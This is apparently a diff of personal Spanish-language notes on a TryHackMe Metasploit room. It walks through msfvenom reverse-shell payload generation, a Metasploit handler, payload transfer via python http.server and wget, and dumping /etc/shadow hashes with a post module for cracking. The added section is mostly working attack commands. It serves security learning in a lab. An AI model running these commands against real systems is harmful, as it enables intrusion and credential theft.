@@ -937,20 +937,71 @@ Room de TryHackMe sobre escaneo, base de datos, msfvenom y explotación con Meta
   - **Python:** `msfvenom -p cmd/unix/reverse_python LHOST=<IP> LPORT=<puerto> -f raw > rev_shell.py`
 
 ## Práctica: payload .elf + post-explotación (Task 6)
-- **Escenario:** VM con usuario `murphy` / password `1q2w3e4r`. Conectar por SSH o navegador; `sudo su` para shell root (facilita las cosas).
-- **Flujo completo:**
-  1. **Generar el payload** `.elf` en la máquina atacante:
-     ```
-     msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=<IP atacante> LPORT=<puerto> -f elf > shell.elf
-     ```
-  2. **Levantar el handler** en Metasploit (mismo payload/LHOST/LPORT) y `run`.
-  3. **Transferir el payload** al target:
-     - En el atacante: `python3 -m http.server 9000`
-     - En el target: `wget http://<IP atacante>:9000/shell.elf`
-  4. **Ejecutar** en el target: `chmod +x shell.elf` → `./shell.elf` → cae la sesión Meterpreter.
-  5. **Dumpear hashes** de otros usuarios con un módulo post (ej. `post/linux/gather/hashdump`):
-     ```
-     run post/linux/gather/hashdump
-     ```
-     o mandando la sesión al background (`CTRL+Z`) y usando el módulo con `set SESSION <id>`.
-- **Lectura del hash (`/etc/shadow`):** formato `usuario:$id$salt$hash:...`. El `$id` indica el algoritmo (`$1`=MD5, `$5`=SHA-256, `$6`=SHA-512, `$y`=yescrypt). Ese valor completo es el "password hash" del otro usuario, y se puede crackear con `hashcat`/`john`.
+
+### La idea en humano
+El objetivo es entrar a una máquina Linux y, una vez adentro, robar los hashes de las contraseñas de sus usuarios. La jugada tiene dos actores:
+
+- **Atacante** (mi Mac, o el AttackBox): acá armo el "anzuelo" (el payload `.elf`) y me quedo esperando la conexión.
+- **Víctima** (la lab machine): acá ejecuto ese anzuelo. Al correrlo, la víctima **me llama de vuelta a mí** (por eso se llama *reverse shell*) y me entrega el control.
+
+El truco mental: msfvenom y el handler son **dos puntas del mismo cable**. Lo que le pongo al payload (payload, `LHOST`, `LPORT`) tiene que ser idéntico en el handler, o la llamada cae en el vacío. Y el orden importa: **primero** dejo el handler escuchando, **después** ejecuto el payload en la víctima.
+
+Cuando la conexión entra, caigo en una sesión **Meterpreter** (una shell con superpoderes) y desde ahí corro un módulo *post* que me vuelca los hashes de `/etc/shadow` sin tener que leer el archivo a mano.
+
+> **Setup propio (sin AttackBox):** se puede hacer todo desde la Mac con la VPN de TryHackMe conectada (Tunnelblick). El `LHOST` es **mi IP dentro del túnel** (la interfaz `utun`, un `192.168.x.x` o `10.x`), no la IP pública ni la de la LAN. Que la IP pública no cambie al conectar la VPN es normal: TryHackMe usa split-tunnel.
+
+### Los comandos (lo que funcionó)
+1. **Generar el payload `.elf`** en el atacante (`LHOST` = mi IP de la VPN):
+   ```
+   msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=<IP_atacante> LPORT=4444 -f elf > shell.elf
+   ```
+2. **Levantar el handler** en Metasploit — mismos payload/LHOST/LPORT que el msfvenom:
+   ```
+   use exploit/multi/handler
+   set payload linux/x86/meterpreter/reverse_tcp
+   set LHOST <IP_atacante>
+   set LPORT 4444
+   run
+   ```
+   Al dar `run` queda esperando: `Started reverse TCP handler on <IP>:4444`.
+3. **Transferir el payload** a la víctima (servidor web temporal en el atacante + descarga en la víctima):
+   ```
+   # en el atacante, en la carpeta donde está shell.elf:
+   python3 -m http.server 9000
+   # en la víctima (por SSH):
+   wget http://<IP_atacante>:9000/shell.elf
+   ```
+4. **Ejecutar en la víctima** → cae la sesión en el handler:
+   ```
+   chmod +x shell.elf
+   ./shell.elf
+   ```
+   En el handler aparece `Meterpreter session 1 opened` y el prompt pasa a `meterpreter >`. (La terminal de la víctima puede quedar "colgada": es normal, el proceso mantiene la conexión viva).
+5. **Dumpear hashes** con un módulo post, directo desde Meterpreter (usa la sesión actual sin setear `SESSION`):
+   ```
+   run post/linux/gather/hashdump
+   ```
+   Alternativa: `background` para volver a `msf >`, y luego `use post/linux/gather/hashdump` + `set SESSION <id>` + `run`.
+
+### Leer el resultado
+La salida trae una línea por usuario con formato de `/etc/shadow`:
+```
+usuario:$id$salt$hash:...
+```
+El `$id` dice el algoritmo (`$1`=MD5, `$5`=SHA-256, `$6`=SHA-512, `$y`=yescrypt). Ese valor completo (`$6$salt$hash...`) **es** el "password hash" del usuario. Si la pregunta pide "el hash del otro usuario", es el del usuario distinto al que usé para entrar. Metasploit además guarda un archivo *unshadowed* en `~/.msf4/loot/` listo para pasárselo a `hashcat`/`john` y crackearlo.
+
+### ¿Por qué entré como root? (nota conceptual importante)
+Duda típica: "si tuve que entrar por SSH y hacer `sudo su` para correr el `.elf`, ¿cuál es la gracia?". La room **regala el acceso a propósito** — es un atajo pedagógico, no un escenario realista.
+
+- **Lo que la room enseña:** la cadena de **post-explotación** (msfvenom → handler → Meterpreter → módulo post). Para practicar eso en aislamiento, te saltean la parte difícil (conseguir ejecución de código) y te ponen directo adentro.
+- **En la vida real NO tenés SSH ni root.** El payload (`.elf`/`.exe`/`.php`) es "la carga" que entregás una vez que encontraste **otra** vía para ejecutar código: subida de archivos vulnerable, RCE en un servicio, cron/binario mal configurado, ingeniería social, etc. La vulnerabilidad es "el cañón"; la room te lo prestó gratis.
+- **El `.elf` NO necesita root para correr.** Cualquier usuario puede ejecutarlo; la sesión Meterpreter hereda los privilegios de quien lo ejecutó. Correrlo como root fue solo porque la consigna lo pidió para simplificar.
+- **Dónde SÍ hizo falta root:** leer `/etc/shadow` (de donde salen los hashes) está restringido a root. Por eso `post/linux/gather/hashdump` necesita privilegios altos. Con un usuario normal daría permiso denegado.
+
+**El flujo real completo** (la room saltea el paso 3 con el `sudo su`):
+```
+1. Encontrar una vuln  → ejecutar el payload (como usuario normal)
+2. Caer en Meterpreter (privilegios bajos)
+3. ESCALAR privilegios → pasar de usuario normal a root   ← el corazón de rooms más avanzadas
+4. Recién ahí, dumpear hashes y demás acciones que piden root
+```
